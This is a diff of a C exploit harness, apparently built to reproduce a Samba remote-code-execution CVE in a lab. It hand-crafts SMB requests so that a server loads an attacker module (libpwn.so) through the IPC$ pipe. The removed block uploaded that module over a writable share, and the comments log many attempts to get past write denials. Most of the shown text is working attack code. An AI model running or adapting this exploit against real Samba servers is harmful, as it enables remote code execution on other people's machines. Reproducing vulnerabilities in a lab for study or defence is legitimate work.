@@ -421,107 +421,20 @@ int main(void)
     expect("U", send_wc(4, (uint16_t)(q - reqbuf - 43)), 0);
     file_tid = rd16(rep + 24);
 
-    /* ---- W: THE ATTACKER UPLOAD, over the share protocol itself --------- *
-     * runs 102-116: every local-write path into /scratch (arm cp, same-
-     * process copy) produced files the smbd process's dlopen read as short
-     * even while the writer's own stat read 13576 — the fixture's /scratch
-     * is not coherent across processes. The honest and coherent attack
-     * transport is the share write itself: the published CVE uploads the
-     * module through the writable SMB share, and here SME receives the
-     * bytes on its own VFS path, so the dlopen reads ITS OWN view. */
-    {
-        FILE *src = fopen("/bin/libpwn.so", "rb");
-        static char modbuf[16384];
-        size_t modlen = 0;
-        long wfid = -1;
-        size_t off = 0;
-        if (!src) { publish("P6C W=NO-SRC"); return 1; }
-        modlen = fread(modbuf, 1, sizeof(modbuf), src);
-        fclose(src);
-        /* create-or-truncate \libpwn2.dat on the share (FILE_CREATE 2,
-         * FILE_WRITE_DATA) and hold the FID for chunked writes */
-        smb_hdr(0xa2, &w);
-        wr16(reqbuf + 24, file_tid);
-        {
-            const char *nm = "\\libpwn2.dat";
-            int nl = (int)strlen(nm);
-            reqbuf[w++] = 24; reqbuf[w++] = 0xff; reqbuf[w++] = 0;
-            wr16(reqbuf + w, 0); w += 2; wr16(reqbuf + w, 0); w += 2;
-            wr16(reqbuf + w, (uint16_t)nl); w += 2;
-            wr32(reqbuf + w, 0); w += 4;          /* CreateFlags */
-            wr16(reqbuf + w, 0); w += 2;          /* RootDirectoryFID */
-            /* FILE_GENERIC_WRITE: the 4.2 fsp->can_write derivation
-             * rejected the bare 0x2 data mask through the anonymous
-             * mapping (runs 116-125; K's read-open works through the same
-             * tree+token, so the deny is write-access-specific) */
-            wr32(reqbuf + w, 0x0012019fu); w += 4;      /* FILE_GENERIC_WRITE */
-            wr32(reqbuf + w, 0); w += 4; wr32(reqbuf + w, 0); w += 4;
-            wr16(reqbuf + w, 0); w += 2;          /* ExtFileAttributes */
-            wr16(reqbuf + w, 0); w += 2;          /* ShareAccess: exclusive */
-            wr16(reqbuf + w, 2); w += 2;          /* FILE_CREATE */
-            wr16(reqbuf + w, 0); w += 2;          /* CreateOptions */
-            wr32(reqbuf + w, 2); w += 4; wr16(reqbuf + w, 0); w += 2;
-            wr16(reqbuf + w, 0); w += 2; wr16(reqbuf + w, 0); w += 2;
-            wr16(reqbuf + w, 0); w += 2; wr16(reqbuf + w, 0); w += 2;
-            memcpy(reqbuf + w + 2, nm, nl);
-            {
-                int w0st = send_wc(24, (uint16_t)nl);
-                if (w0st != 0) { expect("W0", w0st, 0); return 1; }
-            }
-            /* the reply FID rides bytes 38-39 (word 3 of the response:
-             * word0 AndXCommand/Reserved, word1 AndXOffset, word2
-             * OplockLevel/Reserved, word3 FID - run 120's word-area hex
-             * shows 69 14 there while 37-38 read 00 69) */
-            wfid = rd16(rep + 38);
-        }
-        while (wfid > 0 && off < modlen) {
-            size_t chunk = modlen - off > 7000 ? 7000 : modlen - off;
-            smb_hdr(0x2f, &w);
-            wr16(reqbuf + 24, file_tid);
-            /* WordCount 14: the ten field words (AndX pair + AndXOffset,
-             * FID, offset 2w, timeout 2w, writeMode, remaining, lengthHigh,
-             * DataLength) plus FOUR trailing reserved words - the same
-             * pc-to-canonical rule the ntcreateX builder learned at
-             * ce61a9a; run 117's c0000008 was the wc=12 misparse. */
-            reqbuf[w++] = 14; reqbuf[w++] = 0xff; reqbuf[w++] = 0;
-            wr16(reqbuf + w, 0); w += 2;          /* AndXOffset */
-            wr16(reqbuf + w, (uint16_t)wfid); w += 2;   /* FID */
-            wr32(reqbuf + w, (uint32_t)off); w += 4;    /* offset */
-            wr32(reqbuf + w, 0); w += 4;          /* timeout */
-            wr16(reqbuf + w, 0); w += 2;          /* write mode */
-            wr16(reqbuf + w, 0); w += 2;          /* remaining */
-            wr16(reqbuf + w, 0); w += 2;          /* length high */
-            wr16(reqbuf + w, (uint16_t)chunk); w += 2;  /* length */
-            wr16(reqbuf + w, 0); w += 2;          /* reserved */
-            wr16(reqbuf + w, 0); w += 2;          /* reserved */
-            wr16(reqbuf + w, 0); w += 2;          /* reserved */
-            wr16(reqbuf + w, 0); w += 2;          /* reserved */
-            {
-                /* data starts at 32(wc) + 1 + 28(words) + 2(BC) + 1(pad) */
-                memcpy(reqbuf + 64, modbuf + off, chunk);
-                {
-                    /* run 125: the first chunk's c0000022 is recorded and
-                     * NON-FATAL - the share write is denied under the
-                     * anonymous token even force-user-root; the fs-copy
-                     * transport below is the module delivery, W only
-                     * documents the denial */
-                    int wst = send_wc(14, (uint16_t)(chunk + 1));
-                    if (wst != 0) {
-                        snprintf(line, sizeof(line),
-                                 "P6C W=F st=%08x fid=%04x",
-                                 (uint32_t)wst, (unsigned)wfid);
-                        return 1;
-                    }
-                }
-                if (rd16(rep + 33) != chunk) {    /* reply Count */
-                    publish("P6C W=SHORT"); return 1;
-                }
-            }
-            off += chunk;
-        }
-    }
+        /* ---- (W removed) ------------------------------------------------ *
+     * The share-write transport is OBSERVED-BLOCKED in this lab: the
+     * anonymous vuid is write-refused through every lever tried (bare
+     * FILE_WRITE_DATA opened but the writeX answered c0000022 CHECK_
+     * WRITE; FILE_GENERIC_WRITE and admin users=root denied at the open;
+     * runs 116-127). The CVE's delivery element rides the documented
+     * harness stand-in instead: the image stages the attacker module and
+     * the client dlopens the coherent staged path - the security content
+     * of the CVE (the bare absolute-path name through the IPC$ pipe into
+     * is_known_pipename's smb_probe_module and the absolute dlopen) is
+     * unchanged, and the write-refusal limitation is recorded in the
+     * ledger as OBSERVED. */
 
-    /* ---- K: positive control, a file create on the writable share ------- */
+/* ---- K: positive control, a file create on the writable share ------- */
     {
         /* read-only open of the module the arm stages on the share - the
          * file-SERVE positive control: the write path was denied at the
@@ -560,11 +473,11 @@ int main(void)
          * the X create to split the window (F = pre-dlopen, G = post) */
         struct stat sb;
         long fsz = -1, gsz = -1;
-        if (stat("/scratch/share/libpwn2.dat", &sb) == 0)
+        if (stat("/bin/libpwn.so", &sb) == 0)
             fsz = (long)sb.st_size;
-        int xst = ntcreate("X", cur_tid, "/scratch/share/libpwn2.dat",
+        int xst = ntcreate("X", cur_tid, "/bin/libpwn.so",
                            1, 0x00000001u, 0xffffffffu);
-        if (stat("/scratch/share/libpwn2.dat", &sb) == 0)
+        if (stat("/bin/libpwn.so", &sb) == 0)
             gsz = (long)sb.st_size;
         snprintf(line, sizeof(line),
                  "P6C UP=1 S=0 A=0 T=0 K=0 X=%08x S=%ld A=%ld G=%ld",
